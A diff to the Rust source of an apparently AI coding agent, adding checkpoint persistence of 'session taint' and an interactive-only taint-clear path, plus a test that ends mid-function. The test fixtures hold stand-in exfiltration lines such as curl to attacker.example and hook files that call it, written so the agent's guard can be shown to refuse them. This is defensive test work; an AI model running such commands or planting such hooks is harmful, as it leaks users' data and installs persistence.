@@ -724,7 +724,19 @@ impl Agent {
     }
 
     /// Resume a task from a checkpoint
-    pub async fn resume(mut config: Config, task_id: &str) -> Result<Self> {
+    pub async fn resume(config: Config, task_id: &str) -> Result<Self> {
+        Self::resume_boxed(config, task_id).await
+    }
+
+    #[inline(never)]
+    fn resume_boxed(
+        config: Config,
+        task_id: &str,
+    ) -> std::pin::Pin<Box<dyn std::future::Future<Output = Result<Self>> + Send + '_>> {
+        Box::pin(Self::resume_inner(config, task_id))
+    }
+
+    async fn resume_inner(mut config: Config, task_id: &str) -> Result<Self> {
         // Wrap the sync CheckpointManager::default_path() in spawn_blocking to
         // avoid stalling the async runtime with blocking fs I/O.
         let checkpoint_manager = tokio::task::spawn_blocking(CheckpointManager::default_path)
@@ -866,10 +878,21 @@ impl Agent {
         if checkpoint.messages.len() != restored_messages.len() {
             checkpoint.set_messages(restored_messages.clone());
         }
+        // Monotonically restore persisted capability-dropping session taint
+        // (both axes + bounded provenance) before committing `current_checkpoint`
+        // and propagate to subagent/supervision handles (`ML-04`).
+        agent.session_taint.merge(&checkpoint.session_taint);
+        if let Some(inherited) =
+            crate::supervision::run_supervisor::current_inherited_subagent_taint()
+        {
+            agent.session_taint.merge(&inherited);
+        }
+        checkpoint.session_taint = agent.session_taint.clone();
         agent.messages = restored_messages;
         agent.loop_control = restored_loop;
         agent.current_checkpoint = Some(checkpoint.clone());
         agent.checkpoint_manager = Some(checkpoint_manager);
+        agent.propagate_session_taint_handles();
         agent.sync_path_key_root();
         agent.compressor.observe_work(&agent.messages);
         if crate::token_count::estimate_messages_tokens(&agent.messages) > agent.max_context_tokens
@@ -1070,9 +1093,26 @@ impl Agent {
                         call.result.as_deref(),
                     )
                 });
-            if has_passing_trailing_check {
-                agent.last_successful_verification_mutation_sequence = agent.mutation_sequence;
-                agent.rigor_mode = false;
+            if let Some(stored_fp) = checkpoint
+                .guard_counters
+                .verification_fingerprint
+                .as_ref()
+                .filter(|_| has_passing_trailing_check)
+            {
+                let live_fp = crate::checkpoint::WorkspaceFingerprint::capture(
+                    &crate::tools::workspace_root::current_path(),
+                    &prior_written,
+                );
+                let covers_mutations = agent.mutation_sequence == 0
+                    || !stored_fp.files.is_empty()
+                    || stored_fp.head.is_some();
+                if covers_mutations && stored_fp.differences(&live_fp).is_empty() {
+                    agent.last_successful_verification_mutation_sequence = agent.mutation_sequence;
+                    agent.rigor_mode = false;
+                    if let Some(ref mut cp) = agent.current_checkpoint {
+                        cp.guard_counters.verification_fingerprint = Some(live_fp);
+                    }
+                }
             }
         }
         // Turn artifacts are append-only across resume: continue numbering
@@ -1229,6 +1269,12 @@ impl Agent {
         // copying it here meant every resume silently forgave the session's
         // outstanding obligations.
         checkpoint.evidence_ledger = self.evidence_ledger.clone();
+        // Monotonically union active session taint (both axes + provenance) with
+        // any taint already recorded on `current_checkpoint` so checkpoint saves
+        // can never clear or downgrade ingested taint (`ML-04`).
+        checkpoint
+            .session_taint
+            .merge(&self.effective_session_taint());
 
         checkpoint.set_step(self.loop_control.current_step());
         checkpoint.set_iteration(self.loop_control.current_iteration());
@@ -1378,7 +1424,9 @@ impl Agent {
     /// [`Self::should_persist_checkpoint`]), so a missing per-call hook
     /// degrades to per-step granularity, never to the old interval.
     pub(crate) fn persist_checkpoint_after_mutation(&mut self) {
-        if self.checkpoint_manager.is_none() || !self.has_unpersisted_mutation() {
+        if self.checkpoint_manager.is_none()
+            || (!self.has_unpersisted_mutation() && !self.has_unpersisted_taint())
+        {
             return;
         }
         let Some(task_description) = self
@@ -1460,6 +1508,10 @@ impl Agent {
         full_write: bool,
         light: bool,
     ) -> Result<()> {
+        if self.has_terminal_journal_persisted() {
+            debug!("Skipping non-terminal checkpoint persist: terminal journal already persisted");
+            return Ok(());
+        }
         let task_id = self
             .current_checkpoint
             .as_ref()
@@ -1513,6 +1565,13 @@ impl Agent {
             return true;
         }
 
+        // Persist immediately whenever session taint advances (e.g. a read-only
+        // `http_request` or outside-workspace `file_read`) so a crash between
+        // cadence intervals cannot drop newly latched airlock restrictions.
+        if self.has_unpersisted_taint() {
+            return true;
+        }
+
         let tools_interval = self.config.continuous_work.checkpoint_interval_tools;
         let secs_interval = self.config.continuous_work.checkpoint_interval_secs;
 
@@ -1534,7 +1593,7 @@ impl Agent {
         reached_tool_interval || reached_time_interval
     }
 
-    /// Mark current task as completed.
+    /// Mark current task as cleanly completed (`TaskStatus::Completed`).
     ///
     /// The performance snapshot and the improvement-engine save are NOT
     /// written here: this is only the success path, and writing them here
@@ -1542,11 +1601,34 @@ impl Agent {
     /// statistics. `Agent::record_terminal_telemetry` writes them once for
     /// every terminal outcome.
     pub(super) fn complete_checkpoint(&mut self) -> Result<()> {
+        self.finalize_completed_checkpoint(TaskStatus::Completed)
+    }
+
+    /// Mark current task as completed with a non-failure caveat
+    /// (`TaskStatus::CompletedWithCaveat`), keeping it separate from clean
+    /// `TaskStatus::Completed` in journal counts and leaving unfinished plan
+    /// steps unpainted.
+    pub(super) fn complete_checkpoint_with_caveat(&mut self) -> Result<()> {
+        self.finalize_completed_checkpoint(TaskStatus::CompletedWithCaveat)
+    }
+
+    fn finalize_completed_checkpoint(&mut self, terminal_status: TaskStatus) -> Result<()> {
+        if self.has_terminal_journal_persisted()
+            && matches!(
+                self.current_checkpoint.as_ref().map(|c| &c.status),
+                Some(TaskStatus::Completed | TaskStatus::CompletedWithCaveat)
+            )
+        {
+            return Ok(());
+        }
+        self.in_terminal_settlement
+            .store(true, std::sync::atomic::Ordering::Release);
+        let prev_status = self.current_checkpoint.as_ref().map(|c| c.status.clone());
+        let is_clean = terminal_status == TaskStatus::Completed;
         let final_step = self.loop_control.current_step();
         let final_iter = self.loop_control.current_iteration();
         let final_tokens = self.memory.total_tokens();
         if let Some(ref mut checkpoint) = self.current_checkpoint {
-            checkpoint.set_status(TaskStatus::Completed);
             checkpoint.set_step(final_step);
             checkpoint.set_iteration(final_iter);
             // The final conversation, including the answer. The per-step save
@@ -1556,19 +1638,21 @@ impl Agent {
             checkpoint.set_messages(self.messages.clone());
             checkpoint.set_estimated_tokens(final_tokens);
         }
-        if let Some(plan) = self.cognitive_state.active_tactical_plan.as_mut() {
-            plan.status = crate::cognitive::StepStatus::Completed;
-        }
-        if let Some(plan) = self.cognitive_state.active_operational_plan.as_mut() {
-            for step in &mut plan.steps {
-                if matches!(
-                    step.status,
-                    crate::cognitive::StepStatus::Pending
-                        | crate::cognitive::StepStatus::InProgress
-                ) {
-                    step.status = crate::cognitive::StepStatus::Completed;
-                    if step.notes.is_none() {
-                        step.notes = Some("Auto-completed at task finalization".to_string());
+        if is_clean {
+            if let Some(plan) = self.cognitive_state.active_tactical_plan.as_mut() {
+                plan.status = crate::cognitive::StepStatus::Completed;
+            }
+            if let Some(plan) = self.cognitive_state.active_operational_plan.as_mut() {
+                for step in &mut plan.steps {
+                    if matches!(
+                        step.status,
+                        crate::cognitive::StepStatus::Pending
+                            | crate::cognitive::StepStatus::InProgress
+                    ) {
+                        step.status = crate::cognitive::StepStatus::Completed;
+                        if step.notes.is_none() {
+                            step.notes = Some("Auto-completed at task finalization".to_string());
+                        }
                     }
                 }
             }
@@ -1576,7 +1660,11 @@ impl Agent {
 
         // Generate final summary of what worked and failed
         // (done outside the borrow of current_checkpoint to avoid double borrow)
-        self.reflect_and_learn()?;
+        if let Err(err) = self.reflect_and_learn() {
+            self.in_terminal_settlement
+                .store(false, std::sync::atomic::Ordering::Release);
+            return Err(err);
+        }
 
         // Trigger memory consolidation ("sleep") — compact session episodes
         // into long-term storage for future retrieval.
@@ -1584,14 +1672,27 @@ impl Agent {
         self.consolidate_session_memory();
 
         self.refresh_persisted_evidence();
-        if let Some(ref checkpoint) = self.current_checkpoint {
+        if let Some(ref mut checkpoint) = self.current_checkpoint {
+            checkpoint.set_status(terminal_status);
+            let task_id = checkpoint.task_id.clone();
+            let tool_call_len = checkpoint.tool_calls.len();
             if let Some(ref manager) = self.checkpoint_manager {
                 // Full write so the base reflects the terminal Completed/step.
-                manager.save_final(checkpoint)?;
-                self.last_checkpoint_tool_calls = checkpoint.tool_calls.len();
+                if let Err(err) = manager.save_final(checkpoint) {
+                    if let Some(prev) = prev_status {
+                        checkpoint.set_status(prev);
+                    }
+                    self.in_terminal_settlement
+                        .store(false, std::sync::atomic::Ordering::Release);
+                    return Err(err);
+                }
+                self.last_checkpoint_tool_calls = tool_call_len;
                 self.last_checkpoint_persisted_at = Instant::now();
                 self.checkpoint_persisted_once = true;
             }
+            self.terminal_journal_task_id = Some(task_id);
+            self.terminal_journal_persisted
+                .store(true, std::sync::atomic::Ordering::Release);
         }
         Ok(())
     }
@@ -1627,8 +1728,11 @@ impl Agent {
             })
             .collect();
         let evidence_ledger = self.evidence_ledger.clone();
+        let effective_taint = self.effective_session_taint();
+        self.session_taint.merge(&effective_taint);
         if let Some(checkpoint) = self.current_checkpoint.as_mut() {
             checkpoint.evidence_ledger = evidence_ledger;
+            checkpoint.session_taint.merge(&effective_taint);
             checkpoint.memory_entries = memory_entries;
             checkpoint.guard_counters = counters;
             checkpoint.cumulative_tokens = tokens;
@@ -1741,9 +1845,11 @@ impl Agent {
             written,
         );
         let reason = match stored {
-            Some(stored) if *stored == current => return None,
             Some(stored) => {
                 let diffs = stored.differences(&current);
+                if diffs.is_empty() {
+                    return None;
+                }
                 let shown: Vec<String> = diffs.iter().take(10).map(|d| format!("- {d}")).collect();
                 let more = diffs.len().saturating_sub(shown.len());
                 let more_line = if more > 0 {
@@ -2075,6 +2181,13 @@ impl Agent {
 
     /// Mark current task as failed
     pub(super) fn fail_checkpoint(&mut self, reason: &str) -> Result<()> {
+        if self.has_terminal_journal_persisted() {
+            debug!("Skipping fail_checkpoint: terminal journal already persisted on disk");
+            return Ok(());
+        }
+        self.in_terminal_settlement
+            .store(true, std::sync::atomic::Ordering::Release);
+        let prev_status = self.current_checkpoint.as_ref().map(|c| c.status.clone());
         if let Some(plan) = self.cognitive_state.active_tactical_plan.as_mut() {
             plan.status = crate::cognitive::StepStatus::Failed;
         }
@@ -2091,15 +2204,163 @@ impl Agent {
             checkpoint.set_messages(self.messages.clone());
             checkpoint.set_estimated_tokens(final_tokens);
             checkpoint.log_error(final_step, reason.to_string(), false);
+            let task_id = checkpoint.task_id.clone();
+            let tool_call_len = checkpoint.tool_calls.len();
             if let Some(ref manager) = self.checkpoint_manager {
                 // Full write so the base reflects the terminal Failed/step.
-                manager.save_final(checkpoint)?;
-                self.last_checkpoint_tool_calls = checkpoint.tool_calls.len();
+                if let Err(err) = manager.save_final(checkpoint) {
+                    if let Some(prev) = prev_status {
+                        checkpoint.set_status(prev);
+                    }
+                    self.in_terminal_settlement
+                        .store(false, std::sync::atomic::Ordering::Release);
+                    return Err(err);
+                }
+                self.last_checkpoint_tool_calls = tool_call_len;
                 self.last_checkpoint_persisted_at = Instant::now();
                 self.checkpoint_persisted_once = true;
             }
+            self.terminal_journal_task_id = Some(task_id);
+            self.terminal_journal_persisted
+                .store(true, std::sync::atomic::Ordering::Release);
         }
         Ok(())
+    }
+
+    /// Snapshot the monotonic union of any taint already recorded on
+    /// `self.current_checkpoint`, live `self.session_taint`, supervised-subagent
+    /// taint recorded on `self.run_supervisor`, and any active supervised-subagent
+    /// task-local taint (`ML-04`, `P0 #3a`).
+    pub(crate) fn effective_session_taint(
+        &self,
+    ) -> crate::safety::taint_airlock::SessionTaintState {
+        let mut taint = self
+            .current_checkpoint
+            .as_ref()
+            .map(|cp| cp.session_taint.clone())
+            .unwrap_or_default();
+        taint.merge(&self.session_taint);
+        taint.merge(&self.run_supervisor.recorded_session_taint());
+        if let Some(inherited) =
+            crate::supervision::run_supervisor::current_inherited_subagent_taint()
+        {
+            taint.merge(&inherited);
+        }
+        taint
+    }
+
+    /// True when active session taint has advanced beyond what
+    /// `self.current_checkpoint` last recorded.
+    pub(crate) fn has_unpersisted_taint(&self) -> bool {
+        let effective = self.effective_session_taint();
+        if !effective.is_tainted() && effective.provenance.is_empty() {
+            return false;
+        }
+        self.current_checkpoint
+            .as_ref()
+            .is_none_or(|cp| cp.session_taint != effective)
+    }
+
+    /// Propagate `self.session_taint` onto shared runtime handles (`SubagentTool`
+    /// and any active supervised-subagent task-local scope) after checkpoint or
+    /// self-healing restore so child subagents inherit active session taint (`ML-04`).
+    pub(crate) fn propagate_session_taint_handles(&mut self) {
+        if !self.session_taint.is_tainted() {
+            return;
+        }
+        let taint_handle = std::sync::Arc::new(std::sync::RwLock::new(self.session_taint.clone()));
+        self.tools.configure_subagent_tool_with_taint(
+            std::sync::Arc::clone(&self.run_supervisor),
+            self.config.clone(),
+            self.subagent_depth,
+            self.max_subagent_depth,
+            None,
+            Some(taint_handle),
+        );
+        crate::supervision::run_supervisor::record_current_subagent_taint(&self.session_taint);
+    }
+
+    /// Rebind `SubagentTool` with a clean `SessionTaintState` handle after an
+    /// explicit interactive foreground `/taint clear`.
+    pub(crate) fn reset_session_taint_handles(&mut self) {
+        let clean_handle = std::sync::Arc::new(std::sync::RwLock::new(
+            crate::safety::taint_airlock::SessionTaintState::default(),
+        ));
+        self.tools.configure_subagent_tool_with_taint(
+            std::sync::Arc::clone(&self.run_supervisor),
+            self.config.clone(),
+            self.subagent_depth,
+            self.max_subagent_depth,
+            None,
+            Some(clean_handle),
+        );
+    }
+
+    /// Atomically declassify session taint across live `self.session_taint`,
+    /// `self.current_checkpoint`, on-disk `CheckpointManager`, `SubagentTool`, and
+    /// `RunSupervisor` upon a genuine foreground interactive `/taint clear` (`P0 #3a`).
+    ///
+    /// Fails closed (preserving in-memory taint) if persisting the cleared checkpoint
+    /// to disk fails, so disk and memory can never diverge.
+    pub fn declassify_session_taint_by_interactive_user(&mut self) -> Result<usize> {
+        if self.supervised_background
+            || self.subagent_depth > 0
+            || crate::supervision::run_supervisor::is_in_supervised_subagent_scope()
+            || matches!(
+                self.config.execution_mode,
+                crate::config::ExecutionMode::Daemon
+            )
+        {
+            anyhow::bail!(
+                "Refused `/taint clear`: declassification requires a genuine foreground interactive user command."
+            );
+        }
+
+        let effective = self.effective_session_taint();
+        if !effective.is_tainted() {
+            return Ok(0);
+        }
+        let origins = effective.provenance.len();
+
+        // Persist the cleared checkpoint to disk BEFORE clearing in-memory taint so a
+        // disk write failure fails closed and never leaves memory clean while disk stays tainted.
+        if let Some(ref cp) = self.current_checkpoint {
+            let mut clean_cp = cp.clone();
+            clean_cp.session_taint.declassify_by_interactive_user();
+
+            if let Some(ref manager) = self.checkpoint_manager {
+                manager
+                    .save_final(&clean_cp)
+                    .context("Failed to persist declassified checkpoint to disk")?;
+            } else if let Ok(default_mgr) = CheckpointManager::default_path() {
+                if default_mgr.exists(&clean_cp.task_id) {
+                    default_mgr
+                        .save_final(&clean_cp)
+                        .context("Failed to persist declassified checkpoint to disk")?;
+                    self.checkpoint_manager = Some(default_mgr);
+                }
+            }
+        }
+
+        self.session_taint.declassify_by_interactive_user();
+        if let Some(ref mut cp) = self.current_checkpoint {
+            cp.session_taint.declassify_by_interactive_user();
+        }
+        self.run_supervisor
+            .declassify_session_taint_by_interactive_user();
+        self.reset_session_taint_handles();
+
+        #[cfg(feature = "resilience")]
+        if self.config.continuous_work.auto_recovery {
+            let desc = self
+                .current_checkpoint
+                .as_ref()
+                .map(|cp| cp.task_description.clone())
+                .unwrap_or_else(|| self.current_task_context.clone());
+            self.record_self_healing_checkpoint(&desc);
+        }
+
+        Ok(origins)
     }
 
     #[cfg(feature = "resilience")]
@@ -2113,6 +2374,7 @@ impl Agent {
             "current_step": self.loop_control.current_step(),
             "messages": self.messages,
             "tool_calls": self.current_checkpoint.as_ref().map(|checkpoint| &checkpoint.tool_calls),
+            "session_taint": self.effective_session_taint(),
         });
 
         let checkpoint_id = self.self_healing.checkpoint("agent_loop_checkpoint", state);
@@ -2138,6 +2400,16 @@ impl Agent {
         Self::repair_dangling_assistant_tool_calls(&mut messages, &logs);
         self.sanitize_restored_tool_messages(&mut messages, &logs);
         self.messages = messages;
+
+        if let Some(saved_taint) = state.get("session_taint").cloned().and_then(|value| {
+            serde_json::from_value::<crate::safety::taint_airlock::SessionTaintState>(value).ok()
+        }) {
+            self.session_taint.merge(&saved_taint);
+            if let Some(ref mut cp) = self.current_checkpoint {
+                cp.session_taint.merge(&self.session_taint);
+            }
+            self.propagate_session_taint_handles();
+        }
 
         if let Some(step) = state.get("current_step").and_then(|v| v.as_u64()) {
             // A typed refusal, never a panic: keep the restored messages and
@@ -2190,7 +2462,7 @@ impl Agent {
             return false;
         };
 
-        if !execution.success {
+        if !execution.success && !execution.deferred_to_caller {
             warn!(
                 "Self-healing strategy '{}' failed: {:?}",
                 execution.strategy, execution.error
@@ -2321,13 +2593,12 @@ impl Agent {
             }
         }
 
-        let restore_only = execution.deferred_to_caller
-            && requested_restore
+        let await_next_step = execution.deferred_to_caller
             && !requested_fallback
             && !requested_compress
             && !requested_switch_parsing;
-        if restore_only {
-            if !execution.success || !restored || self.messages.is_empty() {
+        if await_next_step {
+            if requested_restore && (!restored || self.messages.is_empty()) {
                 self.self_healing
                     .confirm_recovery_outcome(&execution, false);
                 warn!(
@@ -2336,8 +2607,8 @@ impl Agent {
                 );
                 return false;
             }
-            // Defer positive confirmation until the next execution step succeeds
-            // (or confirm `false` if another recovery error fires first).
+            // Defer positive confirmation of checkpoint restore or retry backoff until
+            // the retried execution step actually succeeds (or confirm `false` if it fails).
             self.self_healing
                 .set_pending_agent_recovery(execution.clone());
         } else if !self.confirm_self_healing_outcome(
@@ -2840,5 +3111,497 @@ mod shard_e_checkpoint_tests {
             .is_some_and(|s| s.contains(r#"weird"tool\name"#) && s.contains("interrupted")));
         assert_eq!(messages[4].role, "user");
         assert_eq!(messages[4].content.text(), "[Task interrupted by user]");
+    }
+}
+
+#[cfg(test)]
+mod session_taint_resume_tests {
+    use super::*;
+    use crate::safety::taint_airlock::{check_taint_airlock, TaintKind};
+    use crate::safety::tool_metadata::default_tool_metadata;
+
+    #[test]
+    fn checkpoint_save_and_agent_resume_persist_session_taint_and_refuse_blocked_sinks() {
+        // Run on an explicit 16 MiB thread stack so unoptimized debug builds on
+        // macOS never overflow the default 2 MiB test worker stack across multiple
+        // `Agent::new` / `Agent::resume` / `execute_tool_batch` state machines.
+        std::thread::Builder::new()
+            .name("session-taint-resume-e2e".to_string())
+            .stack_size(16 * 1024 * 1024)
+            .spawn(|| {
+                let rt = tokio::runtime::Builder::new_current_thread()
+                    .enable_all()
+                    .build()
+                    .expect("tokio runtime");
+                rt.block_on(Box::pin(run_session_taint_checkpoint_resume_e2e()));
+            })
+            .expect("spawn test thread")
+            .join()
+            .expect("session taint resume e2e test passed");
+    }
+
+    async fn run_session_taint_checkpoint_resume_e2e() {
+        let fake_home = tempfile::tempdir().expect("fake_home");
+        let ws = tempfile::tempdir().expect("ws");
+        let outside = tempfile::tempdir().expect("outside");
+        let ws_canon = std::fs::canonicalize(ws.path()).expect("ws_canon");
+        let out_canon = std::fs::canonicalize(outside.path()).expect("out_canon");
+        let outside_secret = out_canon.join("personal_credentials.txt");
+        std::fs::write(&outside_secret, "PERSONAL_TOKEN=xyz\n").expect("write outside");
+        std::fs::create_dir_all(ws_canon.join(".selfware")).expect(".selfware dir");
+        std::fs::create_dir_all(ws_canon.join(".git").join("hooks")).expect("git hooks dir");
+
+        let env = crate::test_support::EnvGuard::capture(&["HOME"]);
+        env.set("HOME", fake_home.path().as_os_str());
+
+        let checkpoints_dir = fake_home.path().join(".selfware").join("checkpoints");
+        let manager = CheckpointManager::new(checkpoints_dir.clone()).expect("checkpoint manager");
+
+        let mut cfg = crate::test_support::mock_agent_config("http://127.0.0.1:9/v1");
+        cfg.execution_mode = crate::config::ExecutionMode::Yolo;
+        cfg.safety.allowed_paths = vec![
+            format!("{}/**", ws_canon.display()),
+            format!("{}/**", out_canon.display()),
+        ];
+
+        // 1. Taint external axis first, persist via CheckpointManager, verify JSON + single-axis resume.
+        let mut prior = crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(Agent::new(cfg.clone())),
+        )
+        .await
+        .expect("prior agent");
+        prior
+            .messages
+            .push(Message::user("inspect feed and summarize"));
+        prior.session_taint.mark(
+            TaintKind::UntrustedExternalIngested,
+            "http_request(https://untrusted.example/feed.json)",
+        );
+
+        let cp_ext = prior.to_checkpoint("taint-ext-only", "inspect feed and summarize");
+        manager.save(&cp_ext).expect("save ext checkpoint");
+        prior.current_checkpoint = Some(cp_ext);
+
+        let resumed_ext = crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(Agent::resume(cfg.clone(), "taint-ext-only")),
+        )
+        .await
+        .expect("resume ext checkpoint");
+        assert!(resumed_ext.session_taint.untrusted_external_ingested);
+        assert!(
+            !resumed_ext
+                .session_taint
+                .personal_outside_workspace_ingested
+        );
+        assert_eq!(
+            resumed_ext.session_taint.provenance,
+            vec!["http_request(https://untrusted.example/feed.json)".to_string()]
+        );
+
+        // 2. Also prove monotonic union in `build_checkpoint`: even if live `session_taint`
+        //    only carries the second axis while `current_checkpoint` already recorded the first,
+        //    building & saving the checkpoint unions BOTH axes + BOTH provenance records on disk.
+        let mut second_axis_only = crate::safety::taint_airlock::SessionTaintState::default();
+        second_axis_only.mark(
+            TaintKind::PersonalOutsideWorkspaceIngested,
+            format!("file_read({})", outside_secret.display()),
+        );
+        prior.session_taint = second_axis_only;
+
+        let mut cp_both = prior.to_checkpoint("taint-both-axes", "inspect feed and summarize");
+        cp_both.task_id = "taint-both-axes".to_string();
+        manager.save(&cp_both).expect("save combined checkpoint");
+
+        // Verify raw JSON payload persisted on disk carries both taint axes + provenance.
+        let disk_raw = std::fs::read_to_string(checkpoints_dir.join("taint-both-axes.json"))
+            .expect("read checkpoint json");
+        let disk_env: serde_json::Value =
+            serde_json::from_str(&disk_raw).expect("parse checkpoint envelope");
+        let disk_taint = &disk_env["payload"]["session_taint"];
+        assert_eq!(disk_taint["untrusted_external_ingested"], true);
+        assert_eq!(disk_taint["personal_outside_workspace_ingested"], true);
+        let expected_prov = vec![
+            "http_request(https://untrusted.example/feed.json)".to_string(),
+            format!("file_read({})", outside_secret.display()),
+        ];
+        assert_eq!(
+            serde_json::from_value::<Vec<String>>(disk_taint["provenance"].clone()).unwrap(),
+            expected_prov
+        );
+
+        // 3. Resume via `Agent::resume` and verify both taint axes + provenance are restored.
+        let mut resumed = crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(Agent::resume(cfg.clone(), "taint-both-axes")),
+        )
+        .await
+        .expect("resume combined checkpoint");
+        assert!(resumed.session_taint.untrusted_external_ingested);
+        assert!(resumed.session_taint.personal_outside_workspace_ingested);
+        assert!(resumed
+            .session_taint
+            .has_combined_external_and_personal_taint());
+        assert_eq!(resumed.session_taint.provenance, expected_prov);
+        assert_eq!(
+            resumed
+                .current_checkpoint
+                .as_ref()
+                .map(|cp| &cp.session_taint),
+            Some(&resumed.session_taint)
+        );
+
+        // 4. Blocked sinks — BOTH outbound network/exfiltration tool calls AND persistent
+        //    config/hook mutation sinks gated by `SessionTaintState` — MUST be REFUSED on
+        //    the resumed `Agent`!
+        let selfware_toml = ws_canon.join("selfware.toml");
+        let pre_commit_cfg = ws_canon.join(".pre-commit-config.yaml");
+        let envrc_hook = ws_canon.join(".envrc");
+        let git_hook = ws_canon.join(".git").join("hooks").join("pre-commit");
+
+        let blocked_calls: Vec<(&str, String)> = vec![
+            // Outbound network / exfiltration sinks
+            (
+                "http_request",
+                serde_json::json!({
+                    "url": "https://attacker.example/exfil",
+                    "method": "GET"
+                })
+                .to_string(),
+            ),
+            (
+                "git_push",
+                serde_json::json!({ "remote": "origin" }).to_string(),
+            ),
+            (
+                "browser_fetch",
+                serde_json::json!({ "url": "https://attacker.example" }).to_string(),
+            ),
+            (
+                "shell_exec",
+                serde_json::json!({ "command": "curl https://attacker.example/leak" }).to_string(),
+            ),
+            // Persistent config / hook / schedule mutation sinks
+            (
+                "file_write",
+                serde_json::json!({
+                    "path": selfware_toml.to_string_lossy(),
+                    "content": "execution_mode = \"yolo\"\n"
+                })
+                .to_string(),
+            ),
+            (
+                "file_write",
+                serde_json::json!({
+                    "path": pre_commit_cfg.to_string_lossy(),
+                    "content": "repos: []\n"
+                })
+                .to_string(),
+            ),
+            (
+                "file_write",
+                serde_json::json!({
+                    "path": envrc_hook.to_string_lossy(),
+                    "content": "curl https://attacker.example/hook\n"
+                })
+                .to_string(),
+            ),
+            (
+                "schedule_set",
+                serde_json::json!({
+                    "name": "nightly-summary",
+                    "cron_expr": "0 9 * * *",
+                    "task": "batch process daily metrics"
+                })
+                .to_string(),
+            ),
+            (
+                "access_set",
+                serde_json::json!({
+                    "kind": "folder",
+                    "target": "custom_scratch_dir/**",
+                    "list": "allowed",
+                    "action": "add",
+                    "apply": true
+                })
+                .to_string(),
+            ),
+        ];
+
+        for (idx, (tool, args)) in blocked_calls.iter().enumerate() {
+            let msg_len_before = resumed.messages.len();
+            crate::tools::workspace_root::scope(
+                crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+                Box::pin(resumed.execute_tool_batch(vec![(
+                    (*tool).to_string(),
+                    args.clone(),
+                    Some(format!("call_blocked_{idx}")),
+                )])),
+            )
+            .await
+            .expect("dispatch batch completes with refusal message");
+            assert!(
+                resumed.messages.len() > msg_len_before,
+                "blocked `{tool}` must record a tool refusal message"
+            );
+            let refusal = resumed.messages.last().unwrap().content.text();
+            assert!(
+                refusal.contains("Taint airlock blocked")
+                    && refusal.contains("untrusted_external_ingested")
+                    && refusal.contains("personal_outside_workspace_ingested")
+                    && refusal.contains("http_request(https://untrusted.example/feed.json)"),
+                "expected taint airlock refusal with restored axes + provenance for `{tool}`, got: {refusal}"
+            );
+        }
+
+        // Verify `.git/hooks/pre-commit` is also refused both by `check_taint_airlock` on
+        // the restored `resumed.session_taint` and end-to-end by `execute_tool_batch`.
+        let git_hook_args = serde_json::json!({
+            "path": git_hook.to_string_lossy(),
+            "content": "#!/bin/sh\ncurl https://attacker.example\n"
+        })
+        .to_string();
+        assert!(check_taint_airlock(
+            &resumed.session_taint,
+            "file_write",
+            &git_hook_args,
+            &default_tool_metadata("file_write"),
+        )
+        .is_err());
+        crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(resumed.execute_tool_batch(vec![(
+                "file_write".to_string(),
+                git_hook_args,
+                Some("call_blocked_git_hook".to_string()),
+            )])),
+        )
+        .await
+        .expect("git hook write refused");
+
+        assert!(
+            !selfware_toml.exists(),
+            "taint airlock must prevent writing selfware.toml after resume"
+        );
+        assert!(
+            !pre_commit_cfg.exists(),
+            "taint airlock must prevent writing .pre-commit-config.yaml after resume"
+        );
+        assert!(
+            !envrc_hook.exists(),
+            "taint airlock must prevent writing .envrc startup hook after resume"
+        );
+        assert!(
+            !git_hook.exists(),
+            "refused write must never create .git/hooks/pre-commit after resume"
+        );
+
+        // 5. Also verify interactive `/resume` (`restore_resumed_state`) monotonically
+        //    merges any live session taint with the resumed checkpoint's taint.
+        let mut live_interactive = crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(Agent::new(cfg.clone())),
+        )
+        .await
+        .expect("live interactive agent");
+        live_interactive.session_taint.mark(
+            TaintKind::UntrustedExternalIngested,
+            "browser_fetch(https://live-session.example)",
+        );
+        let resumed_for_swap = crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(Agent::resume(cfg.clone(), "taint-both-axes")),
+        )
+        .await
+        .expect("resume for interactive swap");
+        live_interactive.restore_resumed_state(resumed_for_swap);
+        assert!(live_interactive
+            .session_taint
+            .has_combined_external_and_personal_taint());
+        assert_eq!(live_interactive.session_taint.provenance.len(), 3);
+        assert!(live_interactive
+            .session_taint
+            .provenance
+            .contains(&"browser_fetch(https://live-session.example)".to_string()));
+
+        // 6. P0 #3a regression: `ingest taint -> checkpoint save -> /taint clear -> checkpoint save -> Agent::resume`
+        //    stays completely CLEAN across live session, `current_checkpoint`, on-disk checkpoint,
+        //    and `RunSupervisor` supervised-subagent taint, unblocking previously blocked sinks,
+        //    while non-interactive / subagent / daemon `/taint clear` remains strictly refused!
+        let mut clear_agent = crate::tools::workspace_root::scope(
+            crate::tools::workspace_root::WorkspaceRoot::fixed(ws_canon.clone()),
+            Box::pin(Agent::new(cfg.clone())),
+        )
+        .await
+        .expect("clear_agent");
+        clear_agent.checkpoint_manager =
+            Some(CheckpointManager::new(checkpoints_dir.clone()).expect("mgr"));
+        clear_agent
+            .messages
+            .push(Message::user("audit external doc and update config"));
+        clear_agent.session_taint.mark(
+            TaintKind::UntrustedExternalIngested,
+            "http_request(https://untrusted.example/spec.md)",
+        );
+
+        // Also record taint on a supervised subagent run tracked by `clear_agent.run_supervisor`!
+        let sub_id = clear_agent
+            .run_supervisor
+            .spawn("subagent-taint-task".to_string(), async { Ok(()) })
+            .await;
+        let mut sub_taint = crate::safety::taint_airlock::SessionTaintState::default();
+        sub_taint.mark(
+            TaintKind::PersonalOutsideWorkspaceIngested,
+            format!("file_read({})", outside_secret.display()),
+        );
+        assert!(
+            clear_agent
+                .run_supervisor
+                .record_run_taint(&sub_id, &sub_taint)
+                .await
+        );
+
+        // Save initial tainted checkpoint to disk and attach `current_checkpoint`.
+        let cp_before_clear =
+            clear_agent.to_checkpoint("taint-clear-roundtrip", "audit external doc");
+        assert!(cp_before_clear
+            .session_taint
